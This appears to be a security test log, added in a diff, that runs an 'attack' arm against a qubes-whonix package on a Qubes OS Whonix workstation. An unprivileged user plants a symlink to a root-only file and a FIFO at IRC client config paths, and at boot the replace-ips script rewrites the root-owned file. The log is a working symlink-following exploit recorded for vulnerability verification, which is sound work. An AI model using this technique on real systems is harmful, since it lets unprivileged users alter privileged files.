@@ -1,0 +1,36 @@
+=== arm: revert (attack) 2026-12-16T06:38:10Z ===
+Qubes release 4.3.2 (R4.3)
+xen-4.19.6-7.fc41.x86_64
+qubes-core-dom0-4.3.53-1.fc41.noarch
+$ sha256sum revert.deb
+c7c9427a30e0accc0ccc4075b42d2621554b6ee1908814423884b07a761a025d
+(same .deb as the one already installed in the template: no reinstall)
+[test-ws:root]$ dpkg-query -W qubes-whonix; sha256sum /usr/lib/qubes-whonix/replace-ips
+qubes-whonix	1:25.9-1
+83b9f878e2e271d63a91c5a8fc3e886328ef66547440c03caa9e35965da5d8d9  /usr/lib/qubes-whonix/replace-ips
+[rc=0]
+[test-ws:root]$ printf "root-secret-header\ndefault_ws = 10.152.152.11\n" > /rw/victim.conf && chmod 600 /rw/victim.conf && sha256sum /rw/victim.conf
+724e74a814120841bf4867c5dfa288b942ef1c570372410c2cc15c9c775d6051  /rw/victim.conf
+[rc=0]
+[test-ws:user]$ rm -rf ~/.xchat2 ~/.config/hexchat; mkdir -p ~/.xchat2 ~/.config/hexchat && ln -s /rw/victim.conf ~/.xchat2/xchat.conf && mkfifo ~/.config/hexchat/hexchat.conf && ls -l ~/.xchat2/xchat.conf ~/.config/hexchat/hexchat.conf
+prw-rw---- 1 user user  0 Dec 16 06:42 /home/user/.config/hexchat/hexchat.conf
+lrwxrwxrwx 1 user user 19 Dec 16 06:42 /home/user/.xchat2/xchat.conf -> /rw/victim.conf
+[rc=0]
+$ qvm-start test-ws
+[test-ws:root]$ timeout 240 systemctl is-system-running --wait; echo "wait rc=$?"; uptime
+wait rc=124
+ 06:43:47 up 5 min,  0 users,  load average: 2.38, 1.29, 0.60
+[rc=0]
+[test-ws:root]$ qubesdb-read /qubes-ip; qubesdb-read /qubes-gateway; systemctl show -p ActiveState,SubState qubes-whonix-postinit; ps -eo pid,etime,cmd | grep "[r]eplace-ips" || echo "no replace-ips process"; journalctl -b -u qubes-whonix-postinit -o cat --no-pager | grep -E "replace-ips INFO|ERROR|filelist updated"
+2026-12-16 06:46:50.199 qrexec-client[614533]: vchan_timeout.c:46:qubes_wait_for_vchan_connection_with_timeout: vchan connection timeout
+2026-12-16 06:46:50.217 qrexec-client[614533]: qrexec-client.c:408:main: qrexec connection timeout
+[rc=125]
+[test-ws:root]$ sha256sum /rw/victim.conf; cat /rw/victim.conf
+e9e1fbabc66b230386037d3d4ca9b5ba36786af786fe7a538e178546637ab30e  /rw/victim.conf
+root-secret-header
+default_ws = 10.137.0.27
+[rc=0]
+[test-ws:root]$ pkill -9 -f /usr/lib/qubes-whonix/replace-ips; rm -f /rw/victim.conf /home/user/.xchat2/xchat.conf /home/user/.config/hexchat/hexchat.conf; true
+[rc=0]
+qvm-shutdown: error: Failed to shut down: test-ws
+=== end revert ===
